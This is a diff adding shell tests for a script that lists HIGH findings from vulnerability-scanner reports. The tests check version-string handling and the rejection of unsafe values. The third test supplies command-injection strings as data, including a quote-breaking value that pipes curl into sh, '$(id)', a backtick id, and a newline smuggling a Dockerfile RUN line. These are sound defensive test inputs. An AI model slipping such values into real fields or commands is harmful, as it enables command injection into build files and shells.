@@ -93,3 +93,50 @@ EOF
   run "${SCRIPT}" "${BATS_TEST_TMPDIR}/bad.json" "${PKGS}"
   [ "$status" -eq 2 ]
 }
+
+# finding <class> <id> <package> <fixed>: a report with that one HIGH finding.
+finding() {
+  jq -n --arg c "$1" --arg id "$2" --arg p "$3" --arg f "$4" \
+    '{SchemaVersion: 2, Results: [{Class: $c, Vulnerabilities: [
+      {VulnerabilityID: $id, PkgName: $p, Severity: "HIGH", FixedVersion: $f}]}]}' \
+    > "${BATS_TEST_TMPDIR}/one.json"
+}
+
+@test "a Go module path with capitals and a list of fixed versions is listed" {
+  finding lang-pkgs GHSA-abcd-1234-wxyz github.com/Azure/go-autorest "0.33.0, v1.2.3+incompatible"
+  run "${SCRIPT}" "${BATS_TEST_TMPDIR}/one.json" "${PKGS}"
+  [ "$status" -eq 0 ]
+  [ "$output" = $'GHSA-abcd-1234-wxyz\tHIGH\tgithub.com/Azure/go-autorest\t0.33.0, v1.2.3+incompatible\tupstream' ]
+}
+
+@test "an epoch and a tilde in an OS version are listed" {
+  finding os-pkgs CVE-2026-3001 libzstd1 "1:1.5.7+dfsg-1~deb13u1"
+  run "${SCRIPT}" "${BATS_TEST_TMPDIR}/one.json" "${PKGS}"
+  [ "$status" -eq 0 ]
+  [ "$output" = $'CVE-2026-3001\tHIGH\tlibzstd1\t1:1.5.7+dfsg-1~deb13u1\tos' ]
+}
+
+# The auto-fix writes the package and the version into a Dockerfile RUN line
+# inside single quotes, and the triage writes them into issues.
+@test "a finding with a quote or a shell character is refused, never listed" {
+  for bad in "1.0'; curl x | sh; '" "1.0\$(id)" $'1.0\nRUN id' '1.0 2.0' '1.0\n'; do
+    finding os-pkgs CVE-2026-3002 libzstd1 "$bad"
+    run "${SCRIPT}" "${BATS_TEST_TMPDIR}/one.json" "${PKGS}"
+    [ "$status" -eq 3 ]
+    [[ "$output" != *$'\tos'* ]]
+  done
+  for bad in "libzstd1'" 'Libzstd1' 'lib/zstd' '-libzstd1'; do
+    finding os-pkgs CVE-2026-3002 "$bad" 1.0
+    printf '%s\n' "$bad" >> "${PKGS}"
+    run "${SCRIPT}" "${BATS_TEST_TMPDIR}/one.json" "${PKGS}" --all
+    [ "$status" -eq 3 ]
+  done
+  for bad in 'CVE-2026-1;id' '' "\`id\`"; do
+    finding lang-pkgs "$bad" golang.org/x/net 0.47.0
+    run "${SCRIPT}" "${BATS_TEST_TMPDIR}/one.json" "${PKGS}"
+    [ "$status" -eq 3 ]
+  done
+  finding lang-pkgs CVE-2026-3003 "golang.org/x/net\$(id)" 0.47.0
+  run "${SCRIPT}" "${BATS_TEST_TMPDIR}/one.json" "${PKGS}"
+  [ "$status" -eq 3 ]
+}
